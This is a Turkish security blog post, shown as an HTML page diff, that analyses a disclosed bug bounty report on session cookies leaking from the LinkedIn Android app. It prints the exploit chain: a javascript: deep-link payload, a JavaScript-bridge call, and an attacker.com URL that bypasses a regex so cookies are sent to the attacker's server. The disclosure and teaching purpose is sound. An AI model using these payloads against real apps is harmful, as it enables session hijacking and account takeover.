@@ -1,0 +1,220 @@
+<!doctype html>
+<html lang="tr">
+
+<head>
+  <meta charset="UTF-8" />
+  <link rel="icon" type="image/x-icon" href="/favicon.ico" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Bug Bounty Rapor Analizi: LinkedIn Android Uygulamasında Cookie Sızıntısı | Gallipoli</title>
+  <meta name="description" content="Bu yazıda, LinkedIn Android uygulamasında keşfedilen bir cookie sızıntısı zafiyetinin detaylı analizini ve raporunu inceleyeceğiz. Raporun içeriği, zafiyetin nasıl keşfedildiği, istismar yöntemleri ve önerilen düzeltme adımlarını kapsamaktadır.">
+  <meta name="robots" content="max-image-preview:large">
+  <meta name="author" content="Simge Yiğit">
+  <meta property="og:site_name" content="Gallipoli">
+  <meta property="og:locale" content="tr_TR">
+  <meta property="og:title" content="Bug Bounty Rapor Analizi: LinkedIn Android Uygulamasında Cookie Sızıntısı | Gallipoli">
+  <meta property="og:description" content="Bu yazıda, LinkedIn Android uygulamasında keşfedilen bir cookie sızıntısı zafiyetinin detaylı analizini ve raporunu inceleyeceğiz. Raporun içeriği, zafiyetin nasıl keşfedildiği, istismar yöntemleri ve önerilen düzeltme adımlarını kapsamaktadır.">
+  <meta property="og:image" content="https://gallipoli.xyz/blogs/img/buglinkedin/1.png">
+  <meta property="og:image:alt" content="Bug Bounty Rapor Analizi: LinkedIn Android Uygulamasında Cookie Sızıntısı">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://gallipoli.xyz/blog/bugrapor-linkedin/">
+  <meta property="article:published_time" content="2026-03-24T12:30:12Z">
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:site" content="@Gallipolixyz">
+  <meta name="twitter:title" content="Bug Bounty Rapor Analizi: LinkedIn Android Uygulamasında Cookie Sızıntısı | Gallipoli">
+  <meta name="twitter:description" content="Bu yazıda, LinkedIn Android uygulamasında keşfedilen bir cookie sızıntısı zafiyetinin detaylı analizini ve raporunu inceleyeceğiz. Raporun içeriği, zafiyetin nasıl keşfedildiği, istismar yöntemleri ve önerilen düzeltme adımlarını kapsamaktadır.">
+  <meta name="twitter:image" content="https://gallipoli.xyz/blogs/img/buglinkedin/1.png">
+  <meta name="twitter:image:alt" content="Bug Bounty Rapor Analizi: LinkedIn Android Uygulamasında Cookie Sızıntısı">
+  <link rel="alternate" type="application/rss+xml" title="Gallipoli Cybersecurity Blog" href="/feed.xml">
+  <link rel="canonical" href="https://gallipoli.xyz/blog/bugrapor-linkedin/">
+  <script id="page-structured-data" type="application/ld+json">{"@context":"https://schema.org","@graph":[{"@type":"Organization","@id":"https://gallipoli.xyz/#organization","name":"Gallipoli","alternateName":["Gallipolixyz","gallipoli.xyz"],"description":[{"@value":"Gallipoli (gallipoli.xyz) is a volunteer cybersecurity community that publishes Turkish and English articles, hosts online events, and offers learning tracks and career support.","@language":"en"},{"@value":"Gallipoli (gallipoli.xyz), Türkçe ve İngilizce yazılar yayımlayan, çevrim içi etkinlikler düzenleyen, eğitim alanları ve kariyer desteği sunan gönüllü bir siber güvenlik topluluğudur.","@language":"tr"}],"slogan":"A hacker saved my life","email":"contact@gallipoli.xyz","url":"https://gallipoli.xyz/","logo":"https://gallipoli.xyz/assets/GallipoliLogo.png","sameAs":["https://www.linkedin.com/company/gallipolixyz/","https://www.youtube.com/@gallipolixyz","https://www.instagram.com/gallipolixyz/","https://x.com/Gallipolixyz","https://t.me/gallipolixyz","https://github.com/gallipolixyz","https://kick.com/gallipolixyz"]},{"@type":"WebSite","@id":"https://gallipoli.xyz/#website","name":"Gallipoli","alternateName":["Gallipolixyz","gallipoli.xyz"],"url":"https://gallipoli.xyz/","publisher":{"@id":"https://gallipoli.xyz/#organization"},"inLanguage":["en","tr"]},{"@type":"WebPage","@id":"https://gallipoli.xyz/blog/bugrapor-linkedin/#webpage","name":"Bug Bounty Rapor Analizi: LinkedIn Android Uygulamasında Cookie Sızıntısı","description":"Bu yazıda, LinkedIn Android uygulamasında keşfedilen bir cookie sızıntısı zafiyetinin detaylı analizini ve raporunu inceleyeceğiz. Raporun içeriği, zafiyetin nasıl keşfedildiği, istismar yöntemleri ve önerilen düzeltme adımlarını kapsamaktadır.","url":"https://gallipoli.xyz/blog/bugrapor-linkedin/","inLanguage":"tr","isPartOf":{"@id":"https://gallipoli.xyz/#website"},"mainEntity":{"@id":"https://gallipoli.xyz/blog/bugrapor-linkedin/#article"},"breadcrumb":{"@id":"https://gallipoli.xyz/blog/bugrapor-linkedin/#breadcrumb"}},{"@type":"BreadcrumbList","@id":"https://gallipoli.xyz/blog/bugrapor-linkedin/#breadcrumb","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://gallipoli.xyz/"},{"@type":"ListItem","position":2,"name":"Blog","item":"https://gallipoli.xyz/blog/"},{"@type":"ListItem","position":3,"name":"Bug Bounty Rapor Analizi: LinkedIn Android Uygulamasında Cookie Sızıntısı","item":"https://gallipoli.xyz/blog/bugrapor-linkedin/"}]},{"@type":"BlogPosting","@id":"https://gallipoli.xyz/blog/bugrapor-linkedin/#article","url":"https://gallipoli.xyz/blog/bugrapor-linkedin/","headline":"Bug Bounty Rapor Analizi: LinkedIn Android Uygulamasında Cookie Sızıntısı","description":"Bu yazıda, LinkedIn Android uygulamasında keşfedilen bir cookie sızıntısı zafiyetinin detaylı analizini ve raporunu inceleyeceğiz. Raporun içeriği, zafiyetin nasıl keşfedildiği, istismar yöntemleri ve önerilen düzeltme adımlarını kapsamaktadır.","inLanguage":"tr","image":"https://gallipoli.xyz/blogs/img/buglinkedin/1.png","keywords":["bug-bounty","android","privacy"],"datePublished":"2026-03-24T12:30:12Z","author":{"@type":"Person","name":"Simge Yiğit"},"publisher":{"@id":"https://gallipoli.xyz/#organization"},"mainEntityOfPage":{"@id":"https://gallipoli.xyz/blog/bugrapor-linkedin/#webpage"}}]}</script>
+  <!-- Google tag (gtag.js) -->
+  <script async src="https://www.googletagmanager.com/gtag/js?id=G-QWGSJB3DHZ"></script>
+  <script>
+    window.dataLayer = window.dataLayer || [];
+    function gtag() { dataLayer.push(arguments); }
+    gtag('js', new Date());
+
+    gtag('config', 'G-QWGSJB3DHZ', { send_page_view: false });
+  </script>
+  <script type="module" crossorigin src="/assets/index-DRYgEn3J.js"></script>
+  <link rel="modulepreload" crossorigin href="/assets/animations-BvHTwIYM.js">
+  <link rel="modulepreload" crossorigin href="/assets/vendor-CJi6exXm.js">
+  <link rel="modulepreload" crossorigin href="/assets/icons-DwQ1p4Bw.js">
+  <link rel="stylesheet" crossorigin href="/assets/index-CpLkmWVE.css">
+</head>
+
+<body>
+  <div id="root"><div class="min-h-screen bg-black text-white"><nav aria-label="Main navigation" lang="en" class="mx-auto flex max-w-5xl flex-wrap gap-4 px-5 pt-5"><a class="underline" href="/">Home</a><a class="underline" href="/about/">About</a><a class="underline" href="/programs/">Programs</a><a class="underline" href="/events/">Events</a><a class="underline" href="/blog/">Blog</a><a class="underline" href="/teams/">Team</a><a class="underline" href="/contact/">Contact</a></nav><main id="main-content" class="mx-auto w-full max-w-5xl px-5 py-10"><nav aria-label="Breadcrumb" class="mb-5"><ol><li><a class="underline" href="/">Home</a></li><li><a class="underline" href="/blog/">Blog</a></li><li aria-current="page">Bug Bounty Rapor Analizi: LinkedIn Android Uygulamasında Cookie Sızıntısı</li></ol></nav><article class="prose prose-invert max-w-none break-words"><header><h1 id="bug-bounty-rapor-analizi-linkedin-android-uygulamasında-cookie-sızıntısı">Bug Bounty Rapor Analizi: LinkedIn Android Uygulamasında Cookie Sızıntısı</h1><p>Simge Yiğit · <time datetime="2026-03-24T12:30:12Z">24 Mart 2026</time></p></header><p><img src="/blogs/img/buglinkedin/1.png" alt="" loading="lazy" decoding="async"/></p>
+<hr/>
+<p>Bu yazımda LinkedIn&#x27;in Android uygulamasında keşfedilen ve kullanıcıların session cookie&#x27;lerinin saldırgana sızdırılmasına olanak tanıyan kritik bir güvenlik açığını detaylı şekilde anlatacağım. Bu zafiyet, dphoeniixx tarafından HackerOne platformu üzerinden raporlanmış ve doğrulanmıştır.</p>
+<hr/>
+<h2 id="önce-temelleri-anlayalım">Önce Temelleri Anlayalım</h2>
+<h3 id="cookie-nedir">Cookie Nedir?</h3>
+<p>Bir web sitesine login olduğunuzda, tarayıcınız sizin kim olduğunuzu hatırlamak için küçük bir metin dosyası saklar. Buna <strong>cookie</strong> denir. LinkedIn&#x27;e giriş yaptığınızda tarayıcınız (veya uygulama içindeki WebView) bir session cookie alır. Bu cookie, sizi tekrar tekrar şifre sormadan tanımlayan bir &quot;dijital kimlik kartı&quot; gibidir. Eğer birisi bu cookie&#x27;yi ele geçirirse, şifrenizi bilmeden hesabınıza tam erişim sağlayabilir — buna <strong>session hijacking</strong> denir.</p>
+<h3 id="webview-nedir">WebView Nedir?</h3>
+<p>Android uygulamaları bazen bir web sayfasını göstermek ister. Bunun için ayrı bir tarayıcı açmak yerine, uygulama içine gömülü bir mini tarayıcı kullanır. Buna <strong>WebView</strong> denir. LinkedIn uygulaması da reklamlara tıkladığınızda, verification sayfalarını açtığında veya external linkleri gösterdiğinde WebView kullanır. Önemli nokta şu: WebView, uygulamanın kendi context&#x27;inde çalıştığı için, normal bir tarayıcıdan farklı olarak uygulamanın cookie&#x27;lerine ve bazı internal fonksiyonlarına erişebilir.</p>
+<h3 id="deep-link-nedir">Deep Link Nedir?</h3>
+<p>Telefonunuzdaki bir link&#x27;e tıkladığınızda, bazen doğrudan bir uygulamanın belirli bir sayfası açılır. Örneğin <code>https://www.linkedin.com/trust/verification</code> gibi bir link, browser yerine doğrudan LinkedIn uygulamasının verification ekranını açabilir. Bu mekanizmaya <strong>deep link</strong> denir. Saldırganlar, deep link&#x27;lerin parametrelerini manipüle ederek uygulamayı beklenmedik davranışlara zorlayabilir.</p>
+<h3 id="static-field-nedir">Static Field Nedir?</h3>
+<p>Programlamada <strong>static</strong> olarak tanımlanan bir değişken, o class&#x27;ın tüm instance&#x27;ları arasında paylaşılır ve uygulama çalıştığı sürece memory&#x27;de kalır. Normal bir değişken her object oluşturulduğunda sıfırdan yaratılırken, static bir field bir kez oluşturulur ve herkes aynı kopyayı kullanır. Bu raporun kalbinde yatan sorun tam olarak budur: cookie&#x27;lerin saklandığı field static olduğu için, bir sayfanın cookie&#x27;leri temizlenmeden bir sonraki sayfaya taşınıyordu.</p>
+<hr/>
+<h2 id="kök-neden-temizlenmeyen-static-arraymap">Kök Neden: Temizlenmeyen Static ArrayMap</h2>
+<p>Tüm bu saldırı zincirinin temelinde yatan sorun, aslında şaşırtıcı derecede basittir.</p>
+<pre><code class="language-java">public final void loadUrl(Uri uri0) {
+    String s = uri0.toString();
+    ...
+    if(this.shouldUseCookies) {
+        CookieManager cookieManager0 = CookieManager.getInstance();
+        ...
+        String s2 = cookieManager0.getCookie(s);
+        ArrayMap arrayMap0 = WebViewerFragment.CUSTOM_HEADERS; // Static field!
+        ...
+        if(s2 != null) {
+            arrayMap0.put(&quot;Cookie&quot;, s2);
+        }
+        this.webView.loadUrl(s, arrayMap0);
+        return;
+    }
+    ...
+}
+</code></pre>
+<p>LinkedIn&#x27;in Android uygulamasında <code>WebViewerFragment</code> adında bir bileşen var. Bu bileşen, uygulama içinde web sayfalarını göstermekten sorumlu. Bu bileşenin <code>loadUrl</code> metodu, bir URL yüklerken şöyle çalışıyor:</p>
+<ol>
+<li>URL&#x27;nin cookie&#x27;lerini al</li>
+<li>Cookie&#x27;leri <code>CUSTOM_HEADERS</code> adlı ArrayMap&#x27;e ekle</li>
+<li>WebView&#x27;a bu header&#x27;larla birlikte URL&#x27;yi yükle</li>
+</ol>
+<p>Sorun şurada: <code>CUSTOM_HEADERS</code> statik bir alan. Yani bu ArrayMap, farklı URL yüklemeleri arasında hiçbir zaman temizlenmiyor. Düşünün ki bir çekmece var ve her açtığınız sayfanın çerezlerini bu çekmeceye koyuyorsunuz, ama çekmeceyi hiç boşaltmıyorsunuz. Sonuç olarak:</p>
+<ol>
+<li><strong>Adım 1:</strong> WebView, <code>linkedin.com</code> adresini açar → LinkedIn çerezleri <code>CUSTOM_HEADERS</code>&#x27;a eklenir.</li>
+<li><strong>Adım 2:</strong> Aynı WebView daha sonra <code>attacker.com</code> adresini açar → <code>CUSTOM_HEADERS</code> hiç temizlenmediği için, LinkedIn çerezleri saldırganın sunucusuna HTTP header olarak gönderilir.</li>
+</ol>
+<p>Bu kadar basit. Ancak bu zafiyeti istismar etmek için saldırganın bu WebView&#x27;ı kontrol edebilmesi gerekiyor. İşte asıl karmaşık ve etkileyici kısım burada başlıyor.</p>
+<hr/>
+<h2 id="saldırı-zinciri-dört-kritik-aşama">Saldırı Zinciri: Dört Kritik Aşama</h2>
+<p>Bu açığı istismar etmek için doğrudan <code>WebViewerFragment</code>&#x27;ı açan bir deep link bulunmuyor. Araştırmacı, hedefe ulaşmak için birden fazla zayıflığı zincirleyerek yaratıcı bir saldırı yolu inşa etmiş.</p>
+<h3 id="aşama-1-scheme-validationdaki-boşluk-javascript-injection">Aşama 1: Scheme Validation&#x27;daki Boşluk (javascript: Injection)</h3>
+<pre><code class="language-java">if(!z2 &amp;&amp; SearchFrameworkPrefetchRepositoryImpl..ExternalSyntheticOutline0.m(2, &quot;trust/verification&quot;, s)) {
+    ...
+    String verificationUrl = uri0.getQueryParameter(&quot;verificationUrl&quot;);
+    ...
+    intent8 = verificationUrlMappingImpl1.neptuneTrustVerification(verificationUrl, ...);
+    ...
+}
+
+public final Intent neptuneTrustVerification(String verificationUrl, ...) {
+    if(verificationUrl == null) {
+        uri1 = null;
+    } else {
+        uri1 = Uri.parse(s);
+        if(uri1.getScheme() == null) {
+            uri1 = null;
+        } else {
+            String host = uri1.getHost();
+            if(!CollectionsKt___CollectionsKt.contains(this.supportedUrls, host) || UriUtil.isSuspectedPathTraversalUri(uri1)) {
+                uri1 = null;
+            }
+        }
+    }
+    ...
+}
+</code></pre>
+<p>LinkedIn uygulamasında <code>https://www.linkedin.com/trust/verification</code> deep link&#x27;i, bir doğrulama WebView&#x27;ını açıyor. Bu WebView&#x27;a yüklenecek URL, <code>verificationUrl</code> parametresinden alınıyor. Uygulama bu URL&#x27;yi açmadan önce bazı kontroller yapıyor:</p>
+<ul>
+<li><strong>Host kontrolü:</strong> URL&#x27;nin host kısmı (örneğin <code>www.linkedin.com</code>) bir whitelist&#x27;e karşı doğrulanıyor.</li>
+<li><strong>Path traversal kontrolü:</strong> URL&#x27;de dizin atlama girişimi var mı diye bakılıyor.</li>
+<li><strong>Şema kontrolü:</strong> URL&#x27;nin <code>https://</code> veya <code>http://</code> ile başlayıp başlamadığı <strong>kontrol edilmiyor</strong>. (Zayıf nokta)</li>
+</ul>
+<p>Bu boşluk sayesinde saldırgan, <code>javascript:</code> şemasını kullanabiliyor. <code>javascript:</code> şeması, bir URL yerine doğrudan JavaScript kodu çalıştırmaya yarar. Şöyle bir URL düşünün:</p>
+<pre><code>javascript://www.linkedin.com/%0aalert(1)
+</code></pre>
+<p>Bu URL&#x27;de <code>//www.linkedin.com/</code> kısmı JavaScript açısından bir yorum satırı olarak yorumlanır (çünkü <code>//</code> ile başlıyor). <code>%0a</code> ise yeni satır karakteridir ve yorum satırını bitirir. Ardından gelen <code>alert(1)</code> gerçek JavaScript kodu olarak çalışır. Host kontrolü ise <code>www.linkedin.com</code>&#x27;u görüp &quot;tamam, güvenli&quot; der.</p>
+<p>Ancak bir komplikasyon var: Uygulama, URL&#x27;ye otomatik olarak bir sorgu parametresi ekliyor:</p>
+<pre><code>javascript://www.linkedin.com/%0aalert(1)?renderContext=trustVerificationDeeplink
+</code></pre>
+<p>Bu eklenen <code>?renderContext=...</code> kısmı JavaScript söz dizimini bozuyor ve kodun çalışmasını engelliyor.</p>
+<p><strong>Bypass:</strong> Araştırmacı, <code>#</code> karakterini kullanarak bunu aşıyor. JavaScript&#x27;te bir string açıp <code>#</code> ile birleştirince, eklenen parametre string&#x27;in bir parçası haline geliyor:</p>
+<pre><code>javascript://www.linkedin.com/%0aalert(&#x27;1#&#x27;)
+</code></pre>
+<p>Parametre eklendikten sonra:</p>
+<pre><code>javascript://www.linkedin.com/%0aalert(&#x27;1?renderContext=trustVerificationDeeplink#&#x27;)
+</code></pre>
+<p>Bu geçerli bir JavaScript ifadesidir ve başarıyla çalışır. Eklenen parametre, string&#x27;in içinde kaybolur.</p>
+<h3 id="aşama-2-javascript-interface-üzerinden-webviewerfragmenta-geçiş">Aşama 2: JavaScript Interface Üzerinden WebViewerFragment&#x27;a Geçiş</h3>
+<pre><code class="language-java">if(verificationWebViewFeature$createJavascriptInterface$10 != null) {
+    webView0.addJavascriptInterface(verificationWebViewFeature$createJavascriptInterface$10, &quot;Android&quot;);
+}
+
+public final class VerificationWebViewFeature.createJavascriptInterface.1 {
+    @JavascriptInterface
+    public final Unit sendWebMessage(String s) {
+        if(s != null) {
+            JSONObject jSONObject0 = s == null ? null : new JSONObject(s);
+            if(jSONObject0 != null) {
+                ...
+                Event event4 = new Event(jSONObject0);
+                verificationWebViewFeature0._receiveWebMessageLiveData.postValue(event4);
+                return Unit.INSTANCE;
+            }
+        }
+    }
+}
+
+public final class VerificationWebViewFragment.createJSObserver.1 extends EventObserver {
+    ...
+    public final boolean onEvent(Object object0) {
+        ...
+        String s3 = VerificationWebViewFragment.getNonEmptyString(&quot;additionalWebViewUrl&quot;, ((JSONObject)object0));
+        if(s3 != null) {
+            WebViewerBundle webViewerBundle0 = WebViewerBundle.create(s3, null, null);
+            verificationWebViewFragment0.webRouterUtil.launchWebViewer(webViewerBundle0);
+        }
+        ...
+    }
+}
+</code></pre>
+<p>Doğrulama WebView&#x27;unda bir <strong>JavaScript Interface</strong> tanımlı. JavaScript Interface, web sayfasındaki JavaScript kodunun, Android uygulamasının Java/Kotlin fonksiyonlarını çağırabilmesini sağlayan bir köprüdür. Bu durumda <code>Android</code> adında bir object WebView&#x27;a enjekte ediliyor ve bu object&#x27;in <code>sendWebMessage</code> adında bir metodu var.</p>
+<p>Araştırmacı, ilk aşamada elde ettiği JavaScript çalıştırma yeteneğini kullanarak şu çağrıyı yapıyor:</p>
+<pre><code class="language-javascript">Android.sendWebMessage(JSON.stringify({
+    additionalWebViewUrl: &quot;https://www.linkedin.com&quot;
+}))
+</code></pre>
+<p>Bu çağrı, uygulamanın <code>launchWebViewer</code> fonksiyonunu tetikliyor ve yeni bir URL&#x27;nin WebView&#x27;da açılmasını sağlıyor. Artık saldırgan, hangi URL&#x27;lerin açılacağını kontrol edebiliyor.</p>
+<h3 id="aşama-3-regex-zayıflığı-ile-doğru-webviewı-zorlamak">Aşama 3: Regex Zayıflığı ile Doğru WebView&#x27;ı Zorlamak</h3>
+<p><code>launchWebViewer</code> fonksiyonu, URL&#x27;yi açmak için hangi client&#x27;ı kullanacağına karar veren bir dizi interceptor kullanıyor. Seçenekler arasında external browser, custom tabs veya in-app WebView var. Saldırganın işine yarayan, <code>WebViewerFragment</code>&#x27;ı kullanan <strong>web_viewer</strong> client&#x27;ı.</p>
+<p>Bu client&#x27;ın seçilmesi için URL&#x27;nin <code>isLinkedInArticleUrl</code> kontrolünden geçmesi gerekiyor. Bu kontrol şu regex&#x27;i kullanıyor:</p>
+<pre><code>(http|https)://www.linkedin(-ei)?.com/pulse/+
+</code></pre>
+<p>Burada kritik bir hata var: <strong>Regex&#x27;te <code>^</code> (start anchor) yok.</strong> Bu, pattern&#x27;ın URL&#x27;nin herhangi bir yerinde match olabileceği anlamına geliyor. Yani saldırgan, kendi URL&#x27;sinin sonuna şunu ekleyerek kontrolü bypass edebiliyor:</p>
+<pre><code>https://attacker.com/steal?http://www.linkedin.com/pulse/1
+</code></pre>
+<p>Regex, URL&#x27;nin ortasında <code>http://www.linkedin.com/pulse/</code> kısmını bulur, match eder ve &quot;evet, bu bir LinkedIn URL&#x27;si&quot; der. Böylece <code>WebViewerFragment</code> zorla açılır.</p>
+<h3 id="aşama-4-zamanlama-ile-cookie-leak">Aşama 4: Zamanlama ile Cookie Leak</h3>
+<p>Artık tüm parçalar yerinde. Saldırı şu sırayla gerçekleşiyor:</p>
+<ol>
+<li>İlk <code>sendWebMessage</code> çağrısı <code>https://www.linkedin.com/...</code> adresini açar. Bu sırada LinkedIn session cookie&#x27;leri <code>CUSTOM_HEADERS</code> static field&#x27;ına yazılır.</li>
+<li>Bir <code>setTimeout</code> (zamanlayıcı) ile kısa bir gecikme sonrasında ikinci <code>sendWebMessage</code> çağrısı yapılır. Bu sefer saldırganın sunucu adresi açılır.</li>
+<li><code>CUSTOM_HEADERS</code> hiç temizlenmediği için, LinkedIn cookie&#x27;leri HTTP header olarak saldırganın sunucusuna gönderilir.</li>
+</ol>
+<p>Sonuç: <strong>Full account takeover.</strong> Saldırgan, kurbanın LinkedIn session cookie&#x27;lerini elde eder ve kurbanın hesabına şifresiz erişim sağlar.</p>
+<hr/>
+<h2 id="bonus-etki-pasif-attack-vektörü">Bonus Etki: Pasif Attack Vektörü</h2>
+<p>Araştırmacı, ilk raporun ardından ek bir saldırı senaryosu daha ortaya koymuş. Bu senaryo, kötü niyetli bir bağlantıya tıklamayı bile gerektirmiyor.</p>
+<p>LinkedIn reklamları da <code>WebViewerFragment</code> içinde açılıyor. Bu demek oluyor ki:</p>
+<ol>
+<li>Kullanıcı, akışındaki herhangi bir reklama tıklar (örneğin bir LinkedIn Business reklamı).</li>
+<li>Reklamın web sitesi WebView&#x27;da açılır ve LinkedIn cookie&#x27;leri <code>CUSTOM_HEADERS</code>&#x27;a yazılır.</li>
+<li>Kullanıcı daha sonra başka bir reklama tıklar (bu sefer saldırganın reklamı).</li>
+<li><code>CUSTOM_HEADERS</code> temizlenmediği için, LinkedIn cookie&#x27;leri saldırganın reklamına otomatik olarak leak edilir.</li>
+</ol>
+<p>Bu senaryonun özellikle tehlikeli olmasının nedeni, kullanıcının herhangi bir şüpheli bağlantıya tıklamamasıdır. Tamamen normal bir kullanım senaryosu olan &quot;akışta reklama tıklama&quot; davranışı, cookie sızıntısına yol açıyor.</p>
+<hr/>
+<h2 id="kapanış">Kapanış</h2>
+<p>Bu rapor, modern mobil uygulama güvenliğinde birçok önemli noktayı gözler önüne seriyor. Tek başına bakıldığında her biri &quot;düşük risk&quot; olarak değerlendirilebilecek dört ayrı zayıflık, ustaca zincirlenerek tam bir full account takeover senaryosuna dönüştürülmüş.</p>
+<p>Özellikle &quot;static field&#x27;larda sensitive data tutma&quot; hatası, basitliğine rağmen gözden kaçması çok kolay bir anti-pattern. Bu tür hataların önlenmesi için kod incelemelerinde &quot;bu değişkenin ömrü ne kadar?&quot; ve &quot;farklı bağlamlar arasında veri sızıntısı olabilir mi?&quot; sorularının sistematik olarak sorulması gerekiyor.</p>
+<p>Güvenlik araştırması perspektifinden ise bu rapor, yüzeysel araçlarla bulunamayacak derin zafiyetlerin hâlâ var olduğunu ve yaratıcı düşüncenin bu alanda ne kadar değerli olduğunu kanıtlıyor.</p>
+<hr/>
+<p><em>Bu analiz, dphoeniixx tarafından HackerOne üzerinden raporlanan ve kamuya açıklanan LinkedIn güvenlik raporuna dayanmaktadır. Orijinal rapora HackerOne&#x27;daki sayfasından ulaşabilirsiniz: <a href="https://hackerone.com/reports/3475626">https://hackerone.com/reports/3475626</a></em></p></article><section class="mt-8" id="related-articles"><h2 class="text-2xl font-bold">İlgili yazılar</h2><ul><li><a class="underline" href="/blog/analiz-sql/">Bug Bounty Rapor Analizi : ownCloud Android — FileContentProvider SQL Injection</a></li><li><a class="underline" href="/blog/evernote/">Bug Bounty Rapor Analizi : 2 click Remote Code execution in Evernote Android</a></li><li><a class="underline" href="/blog/native/">Android Native Katmanı: ELF ve Dinamik Linker</a></li></ul></section><p class="mt-6"><a class="underline" href="/blog/">Tüm yazılar</a></p></main></div></div><script id="initial-article" type="application/json">{"slug":"bugrapor-linkedin","content":"![](/blogs/img/buglinkedin/1.png)\n\n---\n\nBu yazımda LinkedIn'in Android uygulamasında keşfedilen ve kullanıcıların session cookie'lerinin saldırgana sızdırılmasına olanak tanıyan kritik bir güvenlik açığını detaylı şekilde anlatacağım. Bu zafiyet, dphoeniixx tarafından HackerOne platformu üzerinden raporlanmış ve doğrulanmıştır.\n\n---\n\n## Önce Temelleri Anlayalım\n\n### Cookie Nedir?\n\nBir web sitesine login olduğunuzda, tarayıcınız sizin kim olduğunuzu hatırlamak için küçük bir metin dosyası saklar. Buna **cookie** denir. LinkedIn'e giriş yaptığınızda tarayıcınız (veya uygulama içindeki WebView) bir session cookie alır. Bu cookie, sizi tekrar tekrar şifre sormadan tanımlayan bir \"dijital kimlik kartı\" gibidir. Eğer birisi bu cookie'yi ele geçirirse, şifrenizi bilmeden hesabınıza tam erişim sağlayabilir — buna **session hijacking** denir.\n\n### WebView Nedir?\n\nAndroid uygulamaları bazen bir web sayfasını göstermek ister. Bunun için ayrı bir tarayıcı açmak yerine, uygulama içine gömülü bir mini tarayıcı kullanır. Buna **WebView** denir. LinkedIn uygulaması da reklamlara tıkladığınızda, verification sayfalarını açtığında veya external linkleri gösterdiğinde WebView kullanır. Önemli nokta şu: WebView, uygulamanın kendi context'inde çalıştığı için, normal bir tarayıcıdan farklı olarak uygulamanın cookie'lerine ve bazı internal fonksiyonlarına erişebilir.\n\n### Deep Link Nedir?\n\nTelefonunuzdaki bir link'e tıkladığınızda, bazen doğrudan bir uygulamanın belirli bir sayfası açılır. Örneğin `https://www.linkedin.com/trust/verification` gibi bir link, browser yerine doğrudan LinkedIn uygulamasının verification ekranını açabilir. Bu mekanizmaya **deep link** denir. Saldırganlar, deep link'lerin parametrelerini manipüle ederek uygulamayı beklenmedik davranışlara zorlayabilir.\n\n### Static Field Nedir?\n\nProgramlamada **static** olarak tanımlanan bir değişken, o class'ın tüm instance'ları arasında paylaşılır ve uygulama çalıştığı sürece memory'de kalır. Normal bir değişken her object oluşturulduğunda sıfırdan yaratılırken, static bir field bir kez oluşturulur ve herkes aynı kopyayı kullanır. Bu raporun kalbinde yatan sorun tam olarak budur: cookie'lerin saklandığı field static olduğu için, bir sayfanın cookie'leri temizlenmeden bir sonraki sayfaya taşınıyordu.\n\n---\n\n## Kök Neden: Temizlenmeyen Static ArrayMap\n\nTüm bu saldırı zincirinin temelinde yatan sorun, aslında şaşırtıcı derecede basittir.\n\n```java\npublic final void loadUrl(Uri uri0) {\n    String s = uri0.toString();\n    ...\n    if(this.shouldUseCookies) {\n        CookieManager cookieManager0 = CookieManager.getInstance();\n        ...\n        String s2 = cookieManager0.getCookie(s);\n        ArrayMap arrayMap0 = WebViewerFragment.CUSTOM_HEADERS; // Static field!\n        ...\n        if(s2 != null) {\n            arrayMap0.put(\"Cookie\", s2);\n        }\n        this.webView.loadUrl(s, arrayMap0);\n        return;\n    }\n    ...\n}\n```\n\nLinkedIn'in Android uygulamasında `WebViewerFragment` adında bir bileşen var. Bu bileşen, uygulama içinde web sayfalarını göstermekten sorumlu. Bu bileşenin `loadUrl` metodu, bir URL yüklerken şöyle çalışıyor:\n\n1. URL'nin cookie'lerini al\n2. Cookie'leri `CUSTOM_HEADERS` adlı ArrayMap'e ekle\n3. WebView'a bu header'larla birlikte URL'yi yükle\n\nSorun şurada: `CUSTOM_HEADERS` statik bir alan. Yani bu ArrayMap, farklı URL yüklemeleri arasında hiçbir zaman temizlenmiyor. Düşünün ki bir çekmece var ve her açtığınız sayfanın çerezlerini bu çekmeceye koyuyorsunuz, ama çekmeceyi hiç boşaltmıyorsunuz. Sonuç olarak:\n\n1. **Adım 1:** WebView, `linkedin.com` adresini açar → LinkedIn çerezleri `CUSTOM_HEADERS`'a eklenir.\n2. **Adım 2:** Aynı WebView daha sonra `attacker.com` adresini açar → `CUSTOM_HEADERS` hiç temizlenmediği için, LinkedIn çerezleri saldırganın sunucusuna HTTP header olarak gönderilir.\n\nBu kadar basit. Ancak bu zafiyeti istismar etmek için saldırganın bu WebView'ı kontrol edebilmesi gerekiyor. İşte asıl karmaşık ve etkileyici kısım burada başlıyor.\n\n---\n\n## Saldırı Zinciri: Dört Kritik Aşama\n\nBu açığı istismar etmek için doğrudan `WebViewerFragment`'ı açan bir deep link bulunmuyor. Araştırmacı, hedefe ulaşmak için birden fazla zayıflığı zincirleyerek yaratıcı bir saldırı yolu inşa etmiş.\n\n### Aşama 1: Scheme Validation'daki Boşluk (javascript: Injection)\n\n```java\nif(!z2 && SearchFrameworkPrefetchRepositoryImpl..ExternalSyntheticOutline0.m(2, \"trust/verification\", s)) {\n    ...\n    String verificationUrl = uri0.getQueryParameter(\"verificationUrl\");\n    ...\n    intent8 = verificationUrlMappingImpl1.neptuneTrustVerification(verificationUrl, ...);\n    ...\n}\n\npublic final Intent neptuneTrustVerification(String verificationUrl, ...) {\n    if(verificationUrl == null) {\n        uri1 = null;\n    } else {\n        uri1 = Uri.parse(s);\n        if(uri1.getScheme() == null) {\n            uri1 = null;\n        } else {\n            String host = uri1.getHost();\n            if(!CollectionsKt___CollectionsKt.contains(this.supportedUrls, host) || UriUtil.isSuspectedPathTraversalUri(uri1)) {\n                uri1 = null;\n            }\n        }\n    }\n    ...\n}\n```\n\nLinkedIn uygulamasında `https://www.linkedin.com/trust/verification` deep link'i, bir doğrulama WebView'ını açıyor. Bu WebView'a yüklenecek URL, `verificationUrl` parametresinden alınıyor. Uygulama bu URL'yi açmadan önce bazı kontroller yapıyor:\n\n- **Host kontrolü:** URL'nin host kısmı (örneğin `www.linkedin.com`) bir whitelist'e karşı doğrulanıyor.\n- **Path traversal kontrolü:** URL'de dizin atlama girişimi var mı diye bakılıyor.\n- **Şema kontrolü:** URL'nin `https://` veya `http://` ile başlayıp başlamadığı **kontrol edilmiyor**. (Zayıf nokta)\n\nBu boşluk 